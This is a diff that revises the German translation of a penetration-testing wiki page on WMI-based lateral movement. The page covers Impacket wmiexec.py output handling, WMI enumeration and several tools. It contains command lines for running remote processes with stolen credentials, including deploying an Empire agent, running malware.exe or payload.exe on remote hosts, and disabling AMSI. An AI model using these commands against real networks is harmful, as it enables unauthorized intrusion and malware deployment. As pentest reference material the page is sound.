@@ -2,18 +2,30 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Erklärung der Funktionsweise
+## <span class="translation-source-anchor" id="how-it-works-explained"></span>So funktioniert es – erklärt
 
-Auf Hosts können Prozesse geöffnet werden, wenn der Benutzername und entweder das Passwort oder der Hash bekannt sind, indem WMI verwendet wird. Befehle werden von Wmiexec über WMI ausgeführt und bieten eine semi-interaktive Shell-Erfahrung.
+Auf Hosts, für die der Benutzername und entweder das Passwort oder der Hash bekannt sind, können mithilfe von WMI Prozesse gestartet werden. Wmiexec führt Befehle über WMI aus und bietet damit eine halbinteraktive Shell.
 
-**dcomexec.py:** Unter Verwendung verschiedener DCOM-Endpunkte bietet dieses Script eine semi-interaktive Shell ähnlich wie `wmiexec.py`. Der ausgewählte Wert von `-object` bestimmt den Endpunkt; zu den unterstützten Objekten gehören `MMC20.Application`, `ShellWindows` und `ShellBrowserWindow`, wobei letzteres die im ursprünglichen Walkthrough hervorgehobene Shell Browser Window-Technik bereitstellt.<sup>[[2]](#references)[[3]](#references)</sup>
+**dcomexec.py:** Dieses Skript nutzt verschiedene DCOM-Endpunkte und bietet eine halbinteraktive Shell ähnlich wie `wmiexec.py`. Der ausgewählte Wert `-object` bestimmt den Endpunkt. Zu den unterstützten Objekten gehören `MMC20.Application`, `ShellWindows` und `ShellBrowserWindow`, wobei Letzteres die im ursprünglichen Walkthrough hervorgehobene Shell-Browser-Window-Technik bereitstellt.<sup>[[2]](#references)[[3]](#references)</sup>
 
-## WMI-Grundlagen
+### <span class="translation-source-anchor" id="impacket-wmi-output-retrieval"></span>Abruf von Impacket-WMI-Ausgaben
+
+`wmiexec.py` ruft `Win32_Process.Create` über DCOM/WMI mit dem angegebenen Administratorkonto auf. Standardmäßig leitet es stdout und stderr in eine temporäre Datei um, deren Name mit `__` beginnt, gefolgt von einem Zeitstempel, und die sich auf der Freigabe `ADMIN$` des Zielsystems befindet. Die Datei wird über SMB ausgelesen und anschließend gelöscht. Zum Abrufen der Ausgabe sind daher DCOM-Zugriff sowie eine Freigabe erforderlich, in die der Remoteprozess schreiben kann und die über SMB lesbar ist. Mit der Option `-share` wird eine andere Ausgabefreigabe ausgewählt; `-nooutput` führt den Befehl aus, ohne eine SMB-Verbindung herzustellen oder die Ausgabe abzurufen.<sup>[[4]](#references)</sup>
+
+Eine beobachtete Datei `__` in `ADMIN$` kann daher ein kurzlebiges Artefakt mit einem Befehlsergebnis sein und muss keine bereitgestellte ausführbare Datei darstellen.<sup>[[4]](#references)[[5]](#references)</sup> Der berichtete Fall verwendete separat [Windows-Registrierungswerte für Bereitstellung und Rückgabe](../../generic-hacking/exfiltration.md#windows-registry-values-for-staging-and-return) für Befehle, die über DCOM/CIM ausgeführt wurden; das ist nicht der standardmäßige SMB-Ausgabepfad von `wmiexec.py`.<sup>[[5]](#references)</sup>
+
+```bash
+wmiexec.py 'DOMAIN/USER:PASSWORD@target' 'whoami'
+wmiexec.py -nooutput 'DOMAIN/USER:PASSWORD@target' 'whoami'
+```
+
+## <span class="translation-source-anchor" id="wmi-fundamentals"></span>WMI-Grundlagen
 
 ### Namespace
 
-Die hierarchisch im Stil eines Verzeichnisses strukturierte oberste Ebene von WMI ist der Container \root, unter dem zusätzliche Verzeichnisse organisiert sind, die als Namespaces bezeichnet werden.<sup>[[1]](#references)</sup>
-Befehle zum Auflisten von Namespaces:
+WMI ist hierarchisch wie ein Verzeichnis aufgebaut. Der Container der obersten Ebene ist \root; darunter sind weitere Verzeichnisse, sogenannte Namespaces, angeordnet.<sup>[[1]](#references)</sup>
+Befehle zum Auflisten der Namespaces:
+
 ```bash
 # Retrieval of Root namespaces
 gwmi -namespace "root" -Class "__Namespace" | Select Name
@@ -24,28 +36,36 @@ Get-WmiObject -Class "__Namespace" -Namespace "Root" -List -Recurse 2> $null | s
 # Listing of namespaces within "root\cimv2"
 Get-WmiObject -Class "__Namespace" -Namespace "root\cimv2" -List -Recurse 2> $null | select __Namespace | sort __Namespace
 ```
-Klassen innerhalb eines Namespace können mit Folgendem aufgelistet werden:
+
+Klassen innerhalb eines Namespace lassen sich wie folgt auflisten:
+
 ```bash
 gwmwi -List -Recurse # Defaults to "root\cimv2" if no namespace specified
 gwmi -Namespace "root/microsoft" -List -Recurse
 ```
-### **Klassen**
 
-Den Namen einer WMI-Klasse, beispielsweise win32_process, und den Namespace, in dem sie sich befindet, zu kennen, ist für jede WMI-Operation entscheidend.  
-Befehle zum Auflisten von Klassen, die mit `win32` beginnen:
+### <span class="translation-source-anchor" id="classes"></span>**Klassen**
+
+Für alle WMI-Operationen ist es entscheidend, den Namen einer WMI-Klasse, etwa win32_process, und den Namespace zu kennen, in dem sie sich befindet.
+Befehle zum Auflisten der Klassen, deren Name mit `win32` beginnt:
+
 ```bash
 Get-WmiObject -Recurse -List -class win32* | more # Defaults to "root\cimv2"
 gwmi -Namespace "root/microsoft" -List -Recurse -Class "MSFT_MpComput*"
 ```
+
 Aufruf einer Klasse:
+
 ```bash
 # Defaults to "root/cimv2" when namespace isn't specified
 Get-WmiObject -Class win32_share
 Get-WmiObject -Namespace "root/microsoft/windows/defender" -Class MSFT_MpComputerStatus
 ```
-### Methoden
 
-Methoden, die eine oder mehrere ausführbare Funktionen von WMI-Klassen darstellen, können ausgeführt werden.
+### <span class="translation-source-anchor" id="methods"></span>Methoden
+
+Methoden sind eine oder mehrere ausführbare Funktionen von WMI-Klassen und können ausgeführt werden.
+
 ```bash
 # Class loading, method listing, and execution
 $c = [wmiclass]"win32_share"
@@ -57,11 +77,13 @@ $c.methods
 # Method listing and invocation
 Invoke-WmiMethod -Class win32_share -Name Create -ArgumentList @($null, "Description", $null, "Name", $null, "c:\share\path",0)
 ```
-## WMI-Aufzählung
 
-### Status des WMI-Dienstes
+## <span class="translation-source-anchor" id="wmi-enumeration"></span>WMI-Aufzählung
+
+### <span class="translation-source-anchor" id="wmi-service-status"></span>Status des WMI-Dienstes
 
 Befehle zur Überprüfung, ob der WMI-Dienst betriebsbereit ist:
+
 ```bash
 # WMI service status check
 Get-Service Winmgmt
@@ -69,14 +91,18 @@ Get-Service Winmgmt
 # Via CMD
 net start | findstr "Instrumentation"
 ```
-### System- und Prozessinformationen
 
-Sammeln von System- und Prozessinformationen über WMI:
+### <span class="translation-source-anchor" id="system-and-process-information"></span>System- und Prozessinformationen
+
+Erfassen von System- und Prozessinformationen über WMI:
+
 ```bash
 Get-WmiObject -ClassName win32_operatingsystem | select * | more
 Get-WmiObject win32_process | Select Name, Processid
 ```
-Für Angreifer ist WMI ein leistungsstarkes Tool zur Aufzählung vertraulicher Daten über Systeme oder Domains.<sup>[[1]](#references)</sup>
+
+Für Angreifer ist WMI ein leistungsstarkes Werkzeug, um sensible Daten über Systeme oder Domänen aufzulisten.<sup>[[1]](#references)</sup>
+
 ```bash
 wmic computerystem list full /format:list
 wmic process list /format:list
@@ -85,43 +111,55 @@ wmic useraccount list /format:list
 wmic group list /format:list
 wmic sysaccount list /format:list
 ```
-Das Remote-Abfragen von WMI nach bestimmten Informationen, beispielsweise lokalen Administratoren oder angemeldeten Benutzern, ist mit sorgfältiger Befehlszusammenstellung möglich.
 
-### **Manuelles Remote-WMI-Abfragen**
+Mit sorgfältig zusammengestellten Befehlen lassen sich per Fernzugriff gezielt Informationen über WMI abfragen, etwa zu lokalen Administratoren oder angemeldeten Benutzern.
 
-Die unauffällige Identifizierung lokaler Administratoren auf einem Remotecomputer und angemeldeter Benutzer kann durch bestimmte WMI-Abfragen erreicht werden. `wmic` unterstützt außerdem das Lesen aus einer Textdatei, um Befehle gleichzeitig auf mehreren Knoten auszuführen.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="manual-remote-wmi-querying"></span>**Manuelle WMI-Abfragen per Fernzugriff**
 
-Um einen Prozess remote über WMI auszuführen, beispielsweise zur Bereitstellung eines Empire-Agenten, wird die folgende Befehlsstruktur verwendet. Eine erfolgreiche Ausführung wird durch den Rückgabewert "0" angezeigt:<sup>[[1]](#references)</sup>
+Durch gezielte WMI-Abfragen lassen sich lokale Administratoren auf einem Remotecomputer und angemeldete Benutzer unauffällig identifizieren. `wmic` kann außerdem Befehle aus einer Textdatei lesen und so gleichzeitig auf mehreren Knoten ausführen.<sup>[[1]](#references)</sup>
+
+Um einen Prozess per WMI remote auszuführen, beispielsweise um einen Empire-Agenten bereitzustellen, wird die folgende Befehlsstruktur verwendet. Eine erfolgreiche Ausführung wird durch den Rückgabewert „0“ angezeigt:<sup>[[1]](#references)</sup>
+
 ```bash
 wmic /node:hostname /user:user path win32_process call create "empire launcher string here"
 ```
-Dieser Prozess veranschaulicht die Fähigkeit von WMI zur Remote Execution und System Enumeration und hebt seine Nützlichkeit sowohl für die Systemadministration als auch für Pentesting hervor.
 
-## Automatische Tools
+Dieser Prozess veranschaulicht die Möglichkeiten von WMI zur Remoteausführung und Systemaufzählung und hebt den Nutzen sowohl für die Systemadministration als auch für Penetrationstests hervor.
+
+## <span class="translation-source-anchor" id="automatic-tools"></span>Automatische Tools
 
 - [**SharpLateral**](https://github.com/mertdas/SharpLateral):
+
 ```bash
 SharpLateral redwmi HOSTNAME C:\\Users\\Administrator\\Desktop\\malware.exe
 ```
+
 - [**SharpWMI**](https://github.com/GhostPack/SharpWMI)
+
 ```bash
 SharpWMI.exe action=exec [computername=HOST[,HOST2,...]] command=""C:\\temp\\process.exe [args]"" [amsi=disable] [result=true]
 # Stealthier execution with VBS
 SharpWMI.exe action=executevbs [computername=HOST[,HOST2,...]] [script-specification] [eventname=blah] [amsi=disable] [time-specs]
 ```
+
 - [**https://github.com/0xthirteen/SharpMove**](https://github.com/0xthirteen/SharpMove):
+
 ```bash
 SharpMove.exe action=query computername=remote.host.local query="select * from win32_process" username=domain\user password=password
 SharpMove.exe action=create computername=remote.host.local command="C:\windows\temp\payload.exe" amsi=true username=domain\user password=password
 SharpMove.exe action=executevbs computername=remote.host.local eventname=Debug amsi=true username=domain\\user password=password
 ```
-- Du könntest auch **Impacket's `wmiexec`** verwenden.
+
+- Sie könnten auch **`wmiexec` von Impacket** verwenden.
 
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [Windows-Systeme mit Zugangsdaten übernehmen – Teil 3 (WMI und WinRM)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-3-wmi-and-winrm/)
+- [1] [Mit Anmeldedaten Windows-Rechner übernehmen – Teil 3 (WMI und WinRM)](https://blog.ropnop.com/using-credentials-to-own-windows-boxes-part-3-wmi-and-winrm/)
 - [2] [Fortra Impacket – dcomexec.py](https://github.com/fortra/impacket/blob/master/examples/dcomexec.py)
-- [3] [Anfängerleitfaden für das Impacket Tool Kit, Teil 1 – Hacking Articles (Internet Archive)](https://web.archive.org/web/20190822180831/https://www.hackingarticles.in/beginners-guide-to-impacket-tool-kit-part-1/)
+- [3] [Einsteigerhandbuch zum Impacket-Toolkit, Teil 1 – Hacking Articles (Internet Archive)](https://web.archive.org/web/20190822180831/https://www.hackingarticles.in/beginners-guide-to-impacket-tool-kit-part-1/)
+- [4] [Fortra Impacket – wmiexec.py](https://github.com/fortra/impacket/blob/master/examples/wmiexec.py)
+- [5] [Bitdefender – 3AM trifft europäische Schulen](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+
 
 {{#include ../../banners/hacktricks-training.md}}
